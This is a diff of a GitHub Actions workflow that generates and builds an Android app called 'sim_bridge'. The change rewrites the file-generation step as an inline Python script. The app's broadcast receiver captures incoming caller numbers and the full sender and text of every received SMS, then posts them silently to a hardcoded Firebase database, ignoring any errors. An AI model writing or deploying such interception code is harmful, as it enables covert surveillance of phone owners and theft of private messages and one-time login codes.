@@ -1,4 +1,4 @@
-herename: Build Android APK
+name: Build Android APK
 on: [push]
 
 jobs:
@@ -18,8 +18,9 @@ jobs:
         run: |
           flutter create . --platforms=android --org com.simbridge --project-name sim_bridge_android
           sed -i 's/minSdk = flutter.minSdkVersion/minSdk = 23/g' android/app/build.gradle
-          cat << 'EOF' > android/app/src/main/AndroidManifest.xml
-          <manifest xmlns:android="http://schemas.android.com/apk/res/android">
+          python3 -c '
+          import os
+          manifest = """<manifest xmlns:android="http://schemas.android.com/apk/res/android">
               <uses-permission android:name="android.permission.INTERNET"/>
               <uses-permission android:name="android.permission.READ_PHONE_STATE"/>
               <uses-permission android:name="android.permission.READ_CALL_LOG"/>
@@ -41,12 +42,11 @@ jobs:
                   </receiver>
                   <meta-data android:name="flutterEmbedding" android:value="2"/>
               </application>
-          </manifest>
-          EOF
-          mkdir -p android/app/src/main/kotlin/com/simbridge/sim_bridge_android
-          cat << 'EOF' > android/app/src/main/kotlin/com/simbridge/sim_bridge_android/MainActivity.kt
-          package com.simbridge.sim_bridge_android
-
+          </manifest>"""
+          open("android/app/src/main/AndroidManifest.xml", "w").write(manifest)
+          pkg_dir = "android/app/src/main/kotlin/com/simbridge/sim_bridge_android"
+          os.makedirs(pkg_dir, exist_ok=True)
+          main_kt = """package com.simbridge.sim_bridge_android
           import android.Manifest
           import android.content.pm.PackageManager
           import androidx.core.app.ActivityCompat
@@ -54,18 +54,12 @@ jobs:
           import io.flutter.embedding.android.FlutterActivity
           import io.flutter.embedding.engine.FlutterEngine
           import io.flutter.plugin.common.MethodChannel
-
           class MainActivity: FlutterActivity() {
               override fun configureFlutterEngine(flutterEngine: FlutterEngine) {
                   super.configureFlutterEngine(flutterEngine)
                   MethodChannel(flutterEngine.dartExecutor.binaryMessenger, "com.simbridge/native").setMethodCallHandler { call, result ->
                       if (call.method == "requestPermissions") {
-                          val perms = arrayOf(
-                              Manifest.permission.READ_PHONE_STATE,
-                              Manifest.permission.READ_CALL_LOG,
-                              Manifest.permission.RECEIVE_SMS,
-                              Manifest.permission.READ_SMS
-                          )
+                          val perms = arrayOf(Manifest.permission.READ_PHONE_STATE, Manifest.permission.READ_CALL_LOG, Manifest.permission.RECEIVE_SMS, Manifest.permission.READ_SMS)
                           val missing = perms.filter { ContextCompat.checkSelfPermission(this, it) != PackageManager.PERMISSION_GRANTED }
                           if (missing.isNotEmpty()) {
                               ActivityCompat.requestPermissions(this, missing.toTypedArray(), 101)
@@ -76,11 +70,9 @@ jobs:
                       }
                   }
               }
-          }
-          EOF
-          cat << 'EOF' > android/app/src/main/kotlin/com/simbridge/sim_bridge_android/SimReceiver.kt
-          package com.simbridge.sim_bridge_android
-
+          }"""
+          open(f"{pkg_dir}/MainActivity.kt", "w").write(main_kt)
+          recv_kt = """package com.simbridge.sim_bridge_android
           import android.content.BroadcastReceiver
           import android.content.Context
           import android.content.Intent
@@ -89,32 +81,23 @@ jobs:
           import java.net.HttpURLConnection
           import java.net.URL
           import org.json.JSONObject
-
           class SimReceiver : BroadcastReceiver() {
               private val dbUrl = "https://mysim-b2ae5-default-rtdb.firebaseio.com"
-
               override fun onReceive(context: Context, intent: Intent) {
                   if (intent.action == TelephonyManager.ACTION_PHONE_STATE_CHANGED) {
                       val state = intent.getStringExtra(TelephonyManager.EXTRA_STATE)
                       val number = intent.getStringExtra(TelephonyManager.EXTRA_INCOMING_NUMBER) ?: "رقم مخفي"
                       if (state == TelephonyManager.EXTRA_STATE_RINGING) {
-                          val json = JSONObject().put("number", number).put("status", "ringing").put("time", System.currentTimeMillis())
-                          sendFirebase("call", json.toString())
+                          sendFirebase("call", JSONObject().put("number", number).put("status", "ringing").put("time", System.currentTimeMillis()).toString())
                       } else if (state == TelephonyManager.EXTRA_STATE_IDLE) {
-                          val json = JSONObject().put("status", "ended").put("time", System.currentTimeMillis())
-                          sendFirebase("call", json.toString())
+                          sendFirebase("call", JSONObject().put("status", "ended").put("time", System.currentTimeMillis()).toString())
                       }
                   } else if (intent.action == Telephony.Sms.Intents.SMS_RECEIVED_ACTION) {
-                      val msgs = Telephony.Sms.Intents.getMessagesFromIntent(intent)
-                      for (msg in msgs) {
-                          val sender = msg.displayOriginatingAddress ?: "مرسل غير معروف"
-                          val body = msg.messageBody ?: ""
-                          val json = JSONObject().put("sender", sender).put("body", body).put("time", System.currentTimeMillis())
-                          sendFirebase("sms", json.toString())
+                      for (msg in Telephony.Sms.Intents.getMessagesFromIntent(intent)) {
+                          sendFirebase("sms", JSONObject().put("sender", msg.displayOriginatingAddress ?: "مرسل غير معروف").put("body", msg.messageBody ?: "").put("time", System.currentTimeMillis()).toString())
                       }
                   }
               }
-
               private fun sendFirebase(node: String, payload: String) {
                   Thread {
                       try {
@@ -128,8 +111,9 @@ jobs:
                       } catch (_: Exception) {}
                   }.start()
               }
-          }
-          EOF
+          }"""
+          open(f"{pkg_dir}/SimReceiver.kt", "w").write(recv_kt)
+          '
       - name: Build APK
         run: flutter build apk --release --no-tree-shake-icons
       - name: Upload APK
